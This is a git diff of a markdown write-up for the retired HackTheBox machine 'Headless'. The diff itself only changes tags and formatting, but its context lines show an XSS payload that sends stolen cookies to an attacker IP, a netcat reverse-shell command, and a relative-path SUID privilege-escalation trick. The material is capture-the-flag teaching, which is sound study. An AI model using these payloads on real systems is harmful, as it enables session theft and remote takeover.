@@ -5,6 +5,7 @@ date: 2026-08-12
 description: "Full walkthrough of Headless (HTB): XSS via unsanitized headers, cookie theft, and command injection on the dashboard that leads to a reverse shell and root via a relative-path privilege escalation."
 difficulty: easy
 status: Retired
+categories: [HackTheBox]
 tags:
   - htb
   - writeup
@@ -93,7 +94,7 @@ It redirects us to a form for contacting support. The first thing that comes to 
 
 It seems to have some kind of **XSS** detection; we'll see how it works later. The important thing is to check if we can modify a header to sneak an **XSS** through that way
 
-<video controls>
+<video class="embed-video file" controls>
   <source src="/assets/headless/Video1.mp4" type="video/mp4">
   Your browser doesn't support HTML5 video.
 </video>
@@ -104,14 +105,14 @@ Since we saw that we can indeed modify headers, let's try to steal the session c
 <script>var img=new Image(); img.src="http://10.10.15.212:666/?cookie="+btoa(document.cookie);</script>
 ```
 
-<video controls>
+<video class="embed-video file" controls>
   <source src="/assets/headless/Video2.mp4" type="video/mp4">
   Your browser doesn't support HTML5 video.
 </video>
 
 Once we have a valid cookie, we can use it to access **/dashboard**, which, as we remember, returned a **500 (Internal Server Error)**
 
-<video controls>
+<video class="embed-video file" controls>
   <source src="/assets/headless/Video3.mp4" type="video/mp4">
   Your browser doesn't support HTML5 video.
 </video>
@@ -172,7 +173,7 @@ Now let's send ourselves a reverse shell with **netcat (nc)**
 nc -e /bin/bash 10.10.15.212 666
 ```
 
-<video controls>
+<video class="embed-video file" controls>
   <source src="/assets/headless/Video4.mp4" type="video/mp4">
   Your browser doesn't support HTML5 video.
 </video>
@@ -223,7 +224,7 @@ fi
 
 First of all, we can take advantage of the `initdb.sh` call. Since it's executed relatively (`./initdb.sh`), we can create our own file with the same name but with our own instructions. For example, we can make it assign **SUID permissions** to `/bin/bash` so we can spawn a root shell with `/bin/bash -p`
 
-<video controls>
+<video class="embed-video file" controls>
   <source src="/assets/headless/Video5.mp4" type="video/mp4">
   Your browser doesn't support HTML5 video.
 </video>
@@ -243,7 +244,7 @@ if ("<" in message and ">" in message) or ("{{" in message and "}}" in message):
 In a nutshell:
 
 - If the message contains "**HTML**" (**<>**)
-- or contains **jinja / SSTI** (**{{}}**)
+- or contains **jinja / SSTI** ({% raw %}**{{}}**{% endraw %})
 
 Then it activates the "**hack attempt**" mode.
 
